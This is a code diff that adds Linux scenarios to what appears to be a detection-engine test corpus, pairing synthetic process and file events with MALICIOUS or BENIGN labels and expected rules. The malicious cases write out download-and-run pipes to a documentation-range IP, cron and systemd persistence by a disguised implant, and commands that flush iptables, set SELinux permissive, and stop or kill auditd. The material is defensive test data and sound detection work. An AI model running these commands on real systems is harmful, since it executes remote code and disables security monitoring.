@@ -115,9 +115,69 @@ def _user_edits_own_config() -> Scenario:
                     description="Editing ordinary files; a commit message that happens to mention 'history'.")
 
 
+# ---- variations found by the December 2026 audit (D-14, D-17, D-18): the same behaviours, one step sideways
+
+
+def _crontab_and_impostor_persistence() -> Scenario:
+    b = _builder()
+    b.process_create("S", BASH, parent_guid="D", parent_image=SSHD)
+    b.process_create("C", "/usr/bin/crontab", parent_guid="S", parent_image=BASH, command_line="crontab -")
+    b.file_write("C", "/var/spool/cron/crontabs/root", image="/usr/bin/crontab")  # echo '* * * * * ...' | crontab -
+    b.file_write("A", "/etc/cron.d/x", image="/tmp/apt")  # an implant that calls itself "apt"
+    b.file_write("Y", "/etc/systemd/system/ssh.service.d/override.conf", image="/dev/shm/systemd")
+    return Scenario("linux_persistence_variations", MALICIOUS, b.events, frozenset({"linux.persist.startup_location"}),
+                    ("T1053.003",), "crontab from standard input, an implant named after a package manager, and a "
+                                    "unit drop-in.")
+
+
+def _download_and_run_variations() -> Scenario:
+    b = _builder()
+    b.process_create("S", BASH, parent_guid="D", parent_image=SSHD)
+    b.process_create("A", SH, parent_guid="S", parent_image=BASH,
+                     command_line="sh -c 'curl -s http://203.0.113.9/a | /bin/sh'")
+    return Scenario("linux_download_and_run_full_path", MALICIOUS, b.events, frozenset({"linux.exec.remote_shell"}),
+                    ("T1059.004",), "The download is piped into /bin/sh, written with its full path.")
+
+
+def _download_into_python() -> Scenario:
+    b = _builder()
+    b.process_create("B", BASH, parent_guid="D", parent_image=SSHD,
+                     command_line="bash -c 'bash <(curl -s http://203.0.113.9/b); wget -qO- http://203.0.113.9/c | python3'")
+    return Scenario("linux_download_and_run_python", MALICIOUS, b.events, frozenset({"linux.exec.remote_shell"}),
+                    ("T1059.004",), "Process substitution, and a download piped into Python.")
+
+
+def _tamper_variations() -> Scenario:
+    b = _builder()
+    b.process_create("S", BASH, parent_guid="D", parent_image=SSHD)
+    b.process_create("I", "/usr/sbin/iptables", parent_guid="S", parent_image=BASH, command_line="iptables --flush")
+    b.process_create("E", "/usr/sbin/setenforce", parent_guid="S", parent_image=BASH, command_line="setenforce Permissive")
+    b.process_create("V", "/usr/sbin/service", parent_guid="S", parent_image=BASH, command_line="service auditd stop")
+    b.process_create("K", "/usr/bin/pkill", parent_guid="S", parent_image=BASH, command_line="pkill auditd")
+    return Scenario("linux_tamper_variations", MALICIOUS, b.events, frozenset({"linux.defense.tamper"}), ("T1562.001",),
+                    "Long options, `service NAME stop`, and killing the audit daemon.")
+
+
+def _admin_words_that_are_not_actions() -> Scenario:
+    b = _builder()
+    b.process_create("S", BASH, parent_guid="D", parent_image=SSHD)
+    b.process_create("G", BASH, parent_guid="S", parent_image=BASH,
+                     command_line="bash -c 'grep -r \"systemctl stop auditd\" /etc'")
+    b.process_create("C", SH, parent_guid="S", parent_image=BASH, command_line="sh -c \"git commit -m 'history -c fix'\"")
+    b.process_create("T", "/usr/bin/systemctl", parent_guid="S", parent_image=BASH,
+                     command_line="systemctl disable apt-daily.timer ufw-helper")
+    b.file_write("V", "/etc/cron.d/.backup.swp", image=VIM)  # an editor's swap file, not a cron job
+    b.file_write("K", "/etc/systemd/system/docker-abc.scope", image="/usr/bin/dockerd")
+    return Scenario("linux_words_not_actions", BENIGN, b.events,
+                    description="Searching for a command, a commit message, an unrelated unit with a similar name, "
+                                "and an editor's swap file.")
+
+
 def linux_corpus() -> list[Scenario]:
     return [
         _reverse_shell(), _pipe_to_shell_from_tmp(), _web_shell(), _cron_and_key_persistence(),
-        _logs_and_audit_disabled(),
+        _logs_and_audit_disabled(), _crontab_and_impostor_persistence(), _download_and_run_variations(),
+        _download_into_python(), _tamper_variations(),
         _admin_session(), _package_upgrade(), _web_server_normal(), _user_edits_own_config(),
+        _admin_words_that_are_not_actions(),
     ]
